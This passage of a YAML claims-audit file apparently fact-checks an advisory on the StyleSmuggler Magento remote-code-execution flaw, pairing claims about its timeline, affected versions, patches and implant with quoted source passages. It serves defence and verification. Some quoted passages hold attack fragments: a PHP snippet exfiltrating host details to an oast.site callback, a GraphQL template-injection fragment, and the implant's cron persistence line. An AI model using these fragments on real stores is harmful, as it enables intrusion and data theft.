@@ -1,0 +1,689 @@
+# run_id: 2026-12-20T1406Z-audit
+# claims: 502
+# by_kind: {"cited": 245, "derived": 15, "frontmatter": 144, "record-summary": 48, "registry": 1, "uncited": 49}
+# base: ccc202add47dabdf239dd37ccb8f46ecef5bba49
+# iteration: 3
+# role: post-fix
+# in_scope: 469
+# why: {"changed": 78, "class-sweep": 235, "random-sample": 4, "remediated-entry": 152}
+# defect_classes: actions,attribution,count,date,exploitation,fix,modality,revision,scope,uncited,version
+# cached_pages: 357/362
+# shard: 1/8
+# in_shard: 60
+# entries: 6
+claims:
+  - claim_id: "e1952e91d3"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "summary"
+    kind: frontmatter
+    text: "Sansec disclosed StyleSmuggler on 2026-09-05 after finding active exploitation from 2026-09-04: an unauthenticated remote-code-execution chain in Magento Open Source, Adobe Commerce and Adobe Commerce B2B (Adobe lists Commerce 2.4.4 to 2.4.9, Open Source 2.4.6 to 2.4.9 and B2B 1.3.3 to 1.5.3), assigned CVE-2026-75650 (CVSS 10.0). Adobe shipped an emergency hotfix (APSB26-146) on 2026-09-07, three days after the first confirmed compromise; patch level gave no protection during that window, and Adobe recommends rotating every credential the encryption key protects."
+    tags: [date, version, cvss, count, scope, exploitation, fix]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://helpx.adobe.com/security/products/magento/apsb26-146.html :: …y code execution. Adobe is aware of CVE-2026-75650 being exploited in the wild. ### Affected Versions **Product** **Version** **Platform** 2.4.8-2026-aug and earlier 2.4.7-2026-aug and earlier 2.4.6-2026-aug and earlier 2.4.5-2026-aug and earlier 2.4.4-2026-aug and earlier 1.5.2-2026-aug and earlier 1.4.2-2026-aug and earlier 1.3.4-2026-aug and earlier 1.3.3…"
+      - "https://sansec.io/research/stylesmuggler-0day :: …Confirm proper installation: ``` vendor/bin/magento-patches -n status | grep \"39341\\|Status\" ``` Adobe tested the hotfix against the `2026-aug` releases of Adobe Commerce 2.4.4 to 2.4.9, Magento Open Source 2.4.4 to 2.4.9, and Adobe Commerce B2B 1.3.3 to 1.5.3. Older versions in those branches are affected too, but the patch is unverified there. Adobe publis…"
+  - claim_id: "d178e6283f"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "immediate_action"
+    kind: frontmatter
+    text: "Patch Magento/Adobe Commerce now and assume compromise until scanned: Apply Adobe's VULN-39341 hotfix (APSB26-146) and the APSB26-153 update, which fixes the Blockstrap bypass of that hotfix (CVE-2026-103849), to every Adobe Commerce, Adobe Commerce B2B and Magento Open Source instance today, regardless of patch level — a fully patched 2.4.6-p15 store was compromised before the hotfix existed, and moving session storage to Redis or a database does not stop the attack. Before assuming a store is clean, hunt for a background process masquerading as a kernel worker thread, `fc-cache` or `chronyd`, and for a cron entry written directly into the spool file rather than through the crontab command (an empty `crontab -l` is not evidence of a clean host). Where an implant is found, rotate the store's encryption key and every credential it protects — admin passwords, REST/SOAP/GraphQL tokens, OAuth secrets, payment-gateway API credentials, database and SSH/deploy keys — at the source system, since rotating the encryption key alone does not invalidate anything already read."
+    tags: [version, scope, fix]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://sansec.io/research/stylesmuggler-0day :: …L integration tokens, OAuth client secrets, payment gateway API credentials, database credentials, SSH and deploy keys, and third-party extension API keys. Rotate those at the source, not only inside Magento. Rotating the encryption key on its own does not invalidate anything an attacker already read. Sansec Shield blocks every StyleSmuggler variant we have…"
+      - "https://security-hub.ncsc.admin.ch/#/posts/12915 :: …- ##### VULNERABILITY DETAILS: - **Prerequisites:** Network access to the store; GraphQL endpoint reachable (primary observed attack vector). - **Impact Details:** Deploys a Rust implant disguised as a legitimate process (`[kworker/u:8:0]` or `fc-cache`), persisted via cron entries that restart every few minutes and re-add themselves within a second of remov…"
+  - claim_id: "2a84a1ed3a"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "actions[0]"
+    kind: frontmatter
+    text: "Patch every Adobe Commerce, Adobe Commerce B2B and Magento Open Source instance to the VULN-39341 hotfix and the APSB26-153 update (Blockstrap, CVE-2026-103849) now, then hunt for a masquerading background process (kernel-worker-style name, fc-cache, or chronyd) and a cron entry written directly to the spool file before concluding the store is clean; rotate the encryption key and every credential it protects if either is found."
+    tags: [scope, fix]
+    why: changed
+    fetch: cache
+    passages:
+      - "https://sansec.io/research/stylesmuggler-0day :: …ring ``` ## Further reading - [Blockstrap](https://sansec.io/research/blockstrap-magento-rce) (CVE-2026-103849) is a CVSS 10.0 bypass of this patch, fixed in Adobe bulletin APSB26-153 on October 13, 2026. Applying the StyleSmuggler hotfix alone does not stop it. - [Damien Retzinger](https://github.com/damienwebdev) of Graycore published an [in-depth analysis…"
+      - "https://security-hub.ncsc.admin.ch/#/posts/12915 :: …or `fc-cache`), persisted via cron entries that restart every few minutes and re-add themselves within a second of removal. - **Available Mitigations:** - No official vendor patch available; Adobe's next scheduled release is September 8. - **Temporary:** Temporarily disable GraphQL until a fix is released; add `proc_open` to PHP `disable_functions`; mount `/…"
+  - claim_id: "cd252b5487"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "cves[CVE-2026-75650]"
+    kind: frontmatter
+    text: "{\"id\": \"CVE-2026-75650\", \"cvss\": \"10.0\", \"status\": [\"exploited\", \"poc-public\", \"patch-available\", \"cisa-kev\"], \"affected\": \"Adobe Commerce 2.4.4 through 2.4.9; Magento Open Source 2.4.6 through 2.4.9 (Sansec calls 2.4.4 to 2.4.9 affected); Adobe Commerce B2B 1.3.3 through 1.5.3 (all 2026-aug patch levels and earlier)\", \"fixed\": \"Hotfix VULN-39341 (composer patch, not a full point release), released 2026-09-07\", \"auth\": \"pre-auth\", \"vector\": \"zero-click\"}"
+    tags: [date, version, cvss, scope, exploitation, fix]
+    why: class-sweep
+    fetch: cache
+    passages:
+      - "https://sansec.io/research/stylesmuggler-0day :: …ttackers remote code execution. Attacks started September 4th. Adobe published an emergency hotfix on September 7th for CVE-2026-75650, rated CVSS 10.0. Every version from 2.4.4 up to and including 2.4.9 is affected. **Developing investigation.**Sansec is publishing early because stores are being compromised right now. The threat actors are quickly iterating…"
+      - "https://sansec.io/research/stylesmuggler-0day :: …roducts/magento/apsb26-146.html) on September 7 at 20:20 UTC, with priority rating 1, its highest. StyleSmuggler is now CVE-2026-75650, scored CVSS 10.0. The fix ships as a hotfix, not as a full release. Download `VULN-39341-composer-patches.zip` from `repo.magento.com` and apply it as a [composer patch](https://experienceleague.adobe.com/en/docs/commerce-kn…"
+  - claim_id: "7d97665378"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "body"
+    kind: cited
+    text: "Sansec found StyleSmuggler on 2026-09-04 at 22:40 UTC and published the next day because stores were already being compromised, reproducing the full unauthenticated chain on clean Magento Open Source 2.4.7, 2.4.8 and 2.4.9 within hours ("
+    urls: ["https://sansec.io/research/stylesmuggler-0day"]
+    tags: [date, version]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://sansec.io/research/stylesmuggler-0day :: …2026-08-23 | Unsuccessful probes by threat actor | | 2026-09-04 22:20 | First confirmed StyleSmuggler exploitation | | 2026-09-04 23:10 | eComscan flags the implant on unrelated stores | | 2026-09-05 | Sansec reproduces the chain on clean 2.4.7, 2.4.8 and 2.4.9 | | 2026-09-05 07:15 | Sansec Shield starts blocking StyleSmuggler attacks | | 2026-09-05 | Sansec…"
+  - claim_id: "5d9d88cf83"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "body"
+    kind: cited
+    text: "The bug abuses Magento's own template engine through the `styles` property of a `POST /graphql` request to smuggle PHP past existing input safeguards, in two stages: the attacker first writes PHP into a location Magento later re-renders through its template system, then triggers Magento's built-in \"Payment Transaction Failed Reminder\" customer email, and the poisoned content executes when Magento renders that template; nobody needs to open the email, and the attack succeeds even when delivery fails ("
+    urls: ["https://sansec.io/research/stylesmuggler-0day"]
+    tags: [count]
+    why: changed
+    fetch: cache
+    passages:
+      - "https://sansec.io/research/stylesmuggler-0day :: …uggler deliberately triggers Magento's standard **“Payment Transaction Failed Reminder”** email. Unexpected bursts of these messages are a reason to investigate, although legitimate declined payments can generate the same notification. Nobody needs to open the email because the malicious code runs while Magento renders it. The attack can also succeed when em…"
+  - claim_id: "ba1c258ecf"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "body"
+    kind: cited
+    text: "Sansec first documented a failure report under `var/report/` as the poisoned location; Magento host Disrex Group found that both of its infections poisoned `var/log/system.log` instead ("
+    urls: ["https://thehackernews.com/2026/09/unpatched-magento-and-adobe-commerce.html"]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://thehackernews.com/2026/09/unpatched-magento-and-adobe-commerce.html :: …eading, and Disrex does not publish the assembled request. Two locations matter for the first stage. Sansec's published check searches `var/report/` for the marker `X_TRACE_`. Disrex said both of its infections were poisoned through `var/log/system.log` instead and would have been missed by that check, so both directories need searching. The marker has alrea…"
+  - claim_id: "94d50911a2"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "body"
+    kind: cited
+    text: "), and Sansec's page, as read on 2026-12-20, lists attempts aimed at `var/log/system.log` and `var/log/exception.log`, so any file the web user can append to is a target ("
+    urls: ["https://sansec.io/research/stylesmuggler-0day"]
+    tags: [date]
+    why: changed
+    fetch: cache
+    passages:
+      - "https://sansec.io/research/stylesmuggler-0day :: …s &text={{block class=Magento\\Backend\\Block\\Widget\\Grid\\ColumnSet rowUrl=$this.template_styles}} &type=2 ``` Later attempts aimed `styles[first]` at `../var/log/system.log` and `../var/log/exception.log`, so any file the web user can append to is a target. Stage-1 payloads label their own output. One writes `mgproof717.txt` beside the including script and pr…"
+  - claim_id: "9003ef7a1f"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "body"
+    kind: cited
+    text: "Adobe assigned CVE-2026-75650 (CVSS 10.0, CWE-1336) and shipped an emergency hotfix, APSB26-146, on 2026-09-07 at 20:20 UTC with its highest priority rating, three days after the first confirmed exploitation ("
+    urls: ["https://helpx.adobe.com/security/products/magento/apsb26-146.html", "https://sansec.io/research/stylesmuggler-0day"]
+    tags: [date, cvss, count, exploitation, fix]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://helpx.adobe.com/security/products/magento/apsb26-146.html :: date_published: \"2026-09-07\" # meta publishdate **#202020** # Adobe Security Bulletin ## Last updated on Sep 7, 2026 Security update available for Adobe Commerce | APSB26-146 **Bulletin ID** **Date published** **Priority** ### Summary Adobe has released a security update for Adobe Commerce and Magento Open Source. This update resolves a [critical](https://he…"
+      - "https://sansec.io/research/stylesmuggler-0day :: …0:20 UTC, with priority rating 1, its highest. StyleSmuggler is now CVE-2026-75650, scored CVSS 10.0. The fix ships as a hotfix, not as a full release. Download `VULN-39341-composer-patches.zip` from `repo.magento.com` and apply it as a [composer patch](https://experienceleague.adobe.com/en/docs/commerce-knowledge-base/kb/announcements/commerce-apsb26-146).…"
+  - claim_id: "56c5f7ecc0"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "body"
+    kind: cited
+    text: "The fix ships as a composer patch (`VULN-39341`) rather than a point release ("
+    urls: ["https://sansec.io/research/stylesmuggler-0day"]
+    tags: [fix]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://sansec.io/research/stylesmuggler-0day :: …0:20 UTC, with priority rating 1, its highest. StyleSmuggler is now CVE-2026-75650, scored CVSS 10.0. The fix ships as a hotfix, not as a full release. Download `VULN-39341-composer-patches.zip` from `repo.magento.com` and apply it as a [composer patch](https://experienceleague.adobe.com/en/docs/commerce-knowledge-base/kb/announcements/commerce-apsb26-146).…"
+  - claim_id: "22413ed448"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "body"
+    kind: cited
+    text: "Both stores were breached in the roughly eight-hour window before any defense existed, one of them a Magento Open Source 2.4.8 store with Sansec Shield installed, enabled and licensed, hit hours before Shield's first blocking rule went live ("
+    urls: ["https://thehackernews.com/2026/09/unpatched-magento-and-adobe-commerce.html"]
+    tags: [version, count]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://thehackernews.com/2026/09/unpatched-magento-and-adobe-commerce.html :: …n Magento Open Source 2.4.8 and was a Sansec Shield customer, with the module installed, enabled, and licensed. It was hit at 23:10 UTC on September 4, hours before Sansec's first blocking rules for this flaw went live, and Disrex said Shield was active and blocking other malicious traffic against the store at the time. **Store B**, which was not a Shield cu…"
+  - claim_id: "9f908e3c17"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "body"
+    kind: cited
+    text: "One of the two compromises surfaced when a merchant forwarded a failed-transaction email whose template variables had never resolved ("
+    urls: ["https://thehackernews.com/2026/09/unpatched-magento-and-adobe-commerce.html"]
+    tags: [count, scope]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://thehackernews.com/2026/09/unpatched-magento-and-adobe-commerce.html :: …o compromises was surfaced by exactly that email. Rick Bouma, Disrex's co-founder, told The Hacker News that the store emailed its own owner a failed-transaction notice in which the template variables were never resolved: a body full of raw `{{var ...}}` tags, a customer address on a `.invalid` domain, and a total of zero. | Source: Disrex | It reads like a…"
+  - claim_id: "cf2d0771bc"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "body"
+    kind: cited
+    text: "Patch level offered no protection before the hotfix: the first confirmed victim ran Magento 2.4.6-p15 with the July and August 2026 security patches and a clean `security:patch-status` ("
+    urls: ["https://sansec.io/research/stylesmuggler-0day", "https://thehackernews.com/2026/09/unpatched-magento-and-adobe-commerce.html"]
+    tags: [version, fix]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://sansec.io/research/stylesmuggler-0day :: …he full unauthenticated chain on clean **Magento Open Source 2.4.7, 2.4.8 and 2.4.9**. The first victim ran 2.4.6-p15 with the July and August 2026 patches applied and `security:patch-status` clean. Shield blocked a probe against a 2.4.7-p10 store on September 7, so the current patch level is no defence. Moving sessions to Redis or the database does not stop…"
+      - "https://thehackernews.com/2026/09/unpatched-magento-and-adobe-commerce.html :: …ated chain on clean Magento Open Source installations of 2.4.7, 2.4.8, and 2.4.9. Its first victim ran 2.4.6-p15 with Adobe's July and [August 2026 security updates](https://thehackernews.com/2026/08/adobe-patches-three-cvss-100-coldfusion.html) applied, which is the latest patch level Adobe offers for that release line and one that Adobe's [August bulletin]…"
+  - claim_id: "060fbeb0f2"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "body"
+    kind: cited
+    text: "Moving session storage to Redis or a database is not a mitigation either: one merchant's session-storage defense stopped one attempt, and the same operator succeeded eight seconds later through a file uploaded via Magento's custom options ("
+    urls: ["https://sansec.io/research/stylesmuggler-0day"]
+    tags: [count]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://sansec.io/research/stylesmuggler-0day :: …0 store on September 7, so the current patch level is no defence. Moving sessions to Redis or the database does not stop the attack. One merchant reported an attempt that failed against session storage and, eight seconds later, a second attempt that succeeded by using a file uploaded through Magento's custom options instead. Both came from the same operator.…"
+  - claim_id: "d4cf71afa4"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "body"
+    kind: cited
+    text: "On success, the implant is a small Rust binary, which Disrex describes as stripped and statically linked, that installs itself under a hidden directory outside the web root and re-persists through a cron entry written directly into the cron spool file rather than through the crontab command, so an empty `crontab -l` is not evidence of a clean host ("
+    urls: ["https://sansec.io/research/stylesmuggler-0day", "https://thehackernews.com/2026/09/unpatched-magento-and-adobe-commerce.html"]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://sansec.io/research/stylesmuggler-0day :: …ated. Persistence varies between hosts. A second merchant reported a `chronyd` binary on the same day that did install a cron entry, one minute after the binary landed: ``` 57,27 * * * * /tmp/.chrony-<8hex>/chronyd >/dev/null 2>&1 ``` It was written straight into the cron spool file rather than through `crontab -e`, so syslog holds no `REPLACE` line for it.…"
+      - "https://thehackernews.com/2026/09/unpatched-magento-and-adobe-commerce.html :: …gvfsd/gvfsd-user` under the site user's home directory rather than the web root, and a cron entry that restarts it every five minutes. Disrex described the binary as a stripped, statically linked Rust program of roughly 1.9 MB built for x86-64 and arm64, and said the cron entry is written straight to the spool file under `/var/spool/cron/crontabs/`, so the s…"
+  - claim_id: "c9c85ab2e0"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "body"
+    kind: cited
+    text: "It renames its process to pass as a kernel worker thread, the fontconfig cache builder or the NTP daemon, and checks `/proc/self/status` for a tracer before beaconing: with a debugger attached it installs itself but never calls out ("
+    urls: ["https://sansec.io/research/stylesmuggler-0day"]
+    tags: [scope]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://sansec.io/research/stylesmuggler-0day :: …`` Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 ``` The implant reads `TracerPid` from `/proc/self/status`. Traced, it still installs itself but never beacons, which is worth knowing for anyone reproducing this. ### The chronyd variant On September 7 a merchant reported a fourth process name on a host that was already running the fc-cache bui…"
+  - claim_id: "85804e7a47"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "body"
+    kind: cited
+    text: "Command-and-control is disguised as time synchronization: every 60 seconds the implant sends short UDP datagrams to port 123 shaped like NTP server replies, carrying a chunked host telemetry record rather than time data ("
+    urls: ["https://sansec.io/research/stylesmuggler-0day"]
+    tags: [scope]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://sansec.io/research/stylesmuggler-0day :: …rol is disguised as time sync. Every 60 seconds it resolves `ntp.timesync.to` and sends 48-byte UDP packets to port 123 that look like NTP server replies. As of September 7 that name, and `ntp.timesysnc.net`, both resolve to `185.157.160.251`, which is the address to block if you cannot filter by name. Only the first four bytes are really NTP. The rest carri…"
+  - claim_id: "744f571d37"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "body"
+    kind: cited
+    text: "Two details separate it from a genuine NTP client: a real client sends one query per interval, where one observed build burst nine datagrams about ten milliseconds apart every sixty seconds, and every datagram is marked NTP server-mode, which a client has no reason to send ("
+    urls: ["https://sansec.io/research/stylesmuggler-0day"]
+    tags: [count, scope]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://sansec.io/research/stylesmuggler-0day :: …as the legitimate time daemon, and that exclusion hides this build completely. Two things separate the implant from a real NTP client. It emits nine 48-byte datagrams about 10 milliseconds apart every 60 seconds, where a real client sends one. And every datagram is marked NTPv4 **server** mode, which a client has no reason to send at all. This build can rel…"
+  - claim_id: "cfda88bf1d"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "body"
+    kind: cited
+    text: "Sansec's revised page also describes a store compromised on September 9 with a different post-exploitation toolkit: the Global Socket Toolkit's gs-netcat relay, the open-source WraithC2 remote-access tool running under process-name disguises that all report parent process 1, and an edit to Magento's own `vendor/magento/framework/App/View.php` that loads remote code on demand ("
+    urls: ["https://sansec.io/research/stylesmuggler-0day"]
+    tags: [date, scope, exploitation, revision]
+    why: changed
+    fetch: cache
+    passages:
+      - "https://sansec.io/research/stylesmuggler-0day :: …pub/media -type f -name '*.php' ``` ## A different post-exploitation toolkit A store compromised on September 9 had a different approach. First, gs-netcat, from the Global Socket Toolkit, dropped as `pub/defunct` and removed 26 seconds later, with a second copy running from `defunct` in the store root. The file `defunct.dat` contains the relay password. Seco…"
+  - claim_id: "1a9dff91bd"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "body"
+    kind: cited
+    text: "The probe's media-writable flag decides whether the actor's web-shell path, a shell in the product-image cache directory reachable only with a custom request header, can work at all ("
+    urls: ["https://sansec.io/research/stylesmuggler-0day"]
+    tags: [scope]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://sansec.io/research/stylesmuggler-0day :: …e `w_pm` flag decides whether the web shell path would work at all. The marker has the same campaign ID as the dropper, incremented: `ss6_457cfa2fb7_` against `ss5_457cfa2fb7`. This actor came in through StyleSmuggler. We recovered the dropper from a `Store:` request header, and its PHP tags are still JSON-escaped from the record Magento logged it into. Remo…"
+  - claim_id: "abba4a0625"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "body"
+    kind: cited
+    text: "Adobe's bulletin lists Adobe Commerce 2.4.4 to 2.4.9, Magento Open Source 2.4.6 to 2.4.9 and Adobe Commerce B2B 1.3.3 to 1.5.3, each at the 2026-aug patch level and earlier, as affected with no authentication or user interaction required ("
+    urls: ["https://helpx.adobe.com/security/products/magento/apsb26-146.html"]
+    tags: [version, fix]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://helpx.adobe.com/security/products/magento/apsb26-146.html :: (raw page) …026-aug and earlier 2.4.7-2026-aug and earlier 2.4.6-2026-aug and earlier 2.4.5-2026-aug and earlier 2.4.4-2026-aug and earlier All Adobe Commerce B2B 1.5.3-2026-aug and earlier 1.5.2-2026-aug and earlier 1.4.2-2026-aug and earlier 1.3.4-2026-aug and earlier 1.3.3-2026-aug and earlier All Magento Open Source 2.4.9-2026-aug and earlier 2.4.8-2026-aug and earl…"
+      - "https://helpx.adobe.com/security/products/magento/apsb26-146.html :: …y code execution. Adobe is aware of CVE-2026-75650 being exploited in the wild. ### Affected Versions **Product** **Version** **Platform** 2.4.8-2026-aug and earlier 2.4.7-2026-aug and earlier 2.4.6-2026-aug and earlier 2.4.5-2026-aug and earlier 2.4.4-2026-aug and earlier 1.5.2-2026-aug and earlier 1.4.2-2026-aug and earlier 1.3.4-2026-aug and earlier 1.3.3…"
+  - claim_id: "dd6857d585"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "body"
+    kind: cited
+    text: "); Sansec calls every version from 2.4.4 to 2.4.9 affected and says older versions in those branches are affected too but the hotfix is unverified there ("
+    urls: ["https://sansec.io/research/stylesmuggler-0day"]
+    tags: [version, scope]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://sansec.io/research/stylesmuggler-0day :: …Confirm proper installation: ``` vendor/bin/magento-patches -n status | grep \"39341\\|Status\" ``` Adobe tested the hotfix against the `2026-aug` releases of Adobe Commerce 2.4.4 to 2.4.9, Magento Open Source 2.4.4 to 2.4.9, and Adobe Commerce B2B 1.3.3 to 1.5.3. Older versions in those branches are affected too, but the patch is unverified there. Adobe publis…"
+  - claim_id: "a3743fc42a"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "body"
+    kind: cited
+    text: "Switzerland's NCSC issued its own advisory confirming the exploitation and backdoor-persistence risk ("
+    urls: ["https://security-hub.ncsc.admin.ch/#/posts/12915"]
+    tags: [exploitation]
+    why: remediated-entry
+    fetch: cache
+  - claim_id: "837a52fc3f"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "body"
+    kind: cited
+    text: "**Defender takeaway:** patch to the VULN-39341 hotfix and to APSB26-153 regardless of patch level, since Sansec says the hotfix alone does not stop the Blockstrap bypass, CVE-2026-103849 ("
+    urls: ["https://sansec.io/research/stylesmuggler-0day"]
+    tags: [fix]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://sansec.io/research/stylesmuggler-0day :: …ring ``` ## Further reading - [Blockstrap](https://sansec.io/research/blockstrap-magento-rce) (CVE-2026-103849) is a CVSS 10.0 bypass of this patch, fixed in Adobe bulletin APSB26-153 on October 13, 2026. Applying the StyleSmuggler hotfix alone does not stop it. - [Damien Retzinger](https://github.com/damienwebdev) of Graycore published an [in-depth analysis…"
+  - claim_id: "f08020df00"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "body"
+    kind: uncited
+    text: "Disrex's own two compromises sharpen the timeline and the triage picture."
+    tags: [count]
+    why: remediated-entry
+    fetch: cache
+  - claim_id: "4170160ab7"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "body"
+    kind: uncited
+    text: "Disrex's eComscan run on one compromised store returned clean eleven hours after the implant first ran, because the scan was scoped to the document root while the implant sat one directory above it, under the site account's home directory."
+    tags: [count]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://thehackernews.com/2026/09/unpatched-magento-and-adobe-commerce.html :: …while 1,728 cron lines were present, and reported the store clean. The cause was scope rather than a scanner fault, Disrex told The Hacker News: the scheduled scan was pointed at the store's document root, and the implant had installed one directory above it, under the account's home directory. Disrex has since widened the scan path and said it would confirm…"
+      - "https://security-hub.ncsc.admin.ch/#/posts/12915 :: …tmp`, `/var/tmp`, `/dev/shm` with `noexec`; deploy unofficial community patches (Disrex, ProxiBlue, Graycore) and web-server query-string filtering rules; run eComscan (v1.9.7+) with a scan path above the document root. ##### REFERENCES: Primary: - Source Advisory: https://sansec.io/research/stylesmuggler (Sansec discovery advisory with IOCs, attack analysis…"
+  - claim_id: "32f91b1549"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "body"
+    kind: uncited
+    text: "Disrex also names a success indicator the exploit leaves: a `TypeError` from `array_merge()` with an integer argument, logged right after the poisoned include runs; a stealthier variant leaves nothing, so its absence does not clear a host."
+    tags: [exploitation]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://thehackernews.com/2026/09/unpatched-magento-and-adobe-commerce.html :: …t string. A TypeError from `array_merge()` with an integer argument in `system.log`, immediately after the include, is evidence that the exploit succeeded, Disrex said. However, a stealthier variant returns an empty array and leaves nothing in the log. For the process, Disrex said that a genuine kernel thread is owned by root and has no resident memory, so a…"
+      - "https://sansec.io/research/stylesmuggler-0day :: …n\\InvalidArgumentException one per stage-2 attempt Map file provided does not exist. Map file: \"<path>\" FAILED include; its absence on a day carrying the other two lines is the bad case Variable \"$guard\" of required type \"Boolean!\" was not provided. attacker tooling, declared in no Magento schema Requested store is not found (<? PHP source arriving in the St…"
+  - claim_id: "ad7ba6aaa6"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "body"
+    kind: uncited
+    text: "Sansec also documents a second, apparently unrelated actor: a reconnaissance probe sent as an ordinary-looking GraphQL request carries PHP in a request header, reads the kernel string, PHP user, working directory and whether the media directory is writable, and exfiltrates the answer in fragments as externally resolved hostname labels to a public callback service."
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://sansec.io/research/stylesmuggler-0day :: …$k=>$c){@file_get_contents('https://457cfa2fb7d'.$k.'-'.$c.'.daf892t5qau4og8pi4cghbc6fhm1dim3u.oast.site');}?> ``` It reads the kernel and OS string, the PHP user, the working directory, and whether `pub/media` is writable. The result is flattened to `[a-z0-9-]`, cut into 50-character chunks, and each chunk is sent as its own hostname label with an index. Th…"
+      - "https://thehackernews.com/2026/09/unpatched-magento-and-adobe-commerce.html :: …s temporary GraphQL shutdown; unofficial mitigations published by Disrex, ProxiBlue, and Graycore; and two server settings that do not depend on the flaw. Disrex published nginx and Apache rules that block requests carrying the exploit's parameters in the URL query string. Its own test on a live store showed the limit: the same parameters sent in a POST body…"
+  - claim_id: "c2ca415f75"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "body"
+    kind: uncited
+    text: "Any public body or supplier running a storefront, ticketing portal or fee-payment system on this platform is in the affected population."
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://helpx.adobe.com/security/products/magento/apsb26-146.html :: …y code execution. Adobe is aware of CVE-2026-75650 being exploited in the wild. ### Affected Versions **Product** **Version** **Platform** 2.4.8-2026-aug and earlier 2.4.7-2026-aug and earlier 2.4.6-2026-aug and earlier 2.4.5-2026-aug and earlier 2.4.4-2026-aug and earlier 1.5.2-2026-aug and earlier 1.4.2-2026-aug and earlier 1.3.4-2026-aug and earlier 1.3.3…"
+  - claim_id: "b57b22e46e"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "body"
+    kind: derived
+    text: "**Triage:** the exploitation trigger is Magento's own \"Payment Transaction Failed Reminder\" email, so an unexplained burst of these messages, especially with unresolved template placeholders or Magento's template-error fallback text, is a tell that costs no extra tooling; legitimate declined payments produce the same notification, so treat a burst as a lead, not a confirmation."
+    tags: [exploitation]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://sansec.io/research/stylesmuggler-0day :: …uggler deliberately triggers Magento's standard **“Payment Transaction Failed Reminder”** email. Unexpected bursts of these messages are a reason to investigate, although legitimate declined payments can generate the same notification. Nobody needs to open the email because the malicious code runs while Magento renders it. The attack can also succeed when em…"
+      - "https://thehackernews.com/2026/09/unpatched-magento-and-adobe-commerce.html :: …from `/proc/<pid>/exe` as well as the file. Unexpected bursts of \"Payment Transaction Failed Reminder\" emails are a reason to investigate, Sansec said, although legitimate declined payments generate the same notification. One of Disrex's two compromises was surfaced by exactly that email. Rick Bouma, Disrex's co-founder, told The Hacker News that the store e…"
+  - claim_id: "ff083fd0d8"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "body"
+    kind: derived
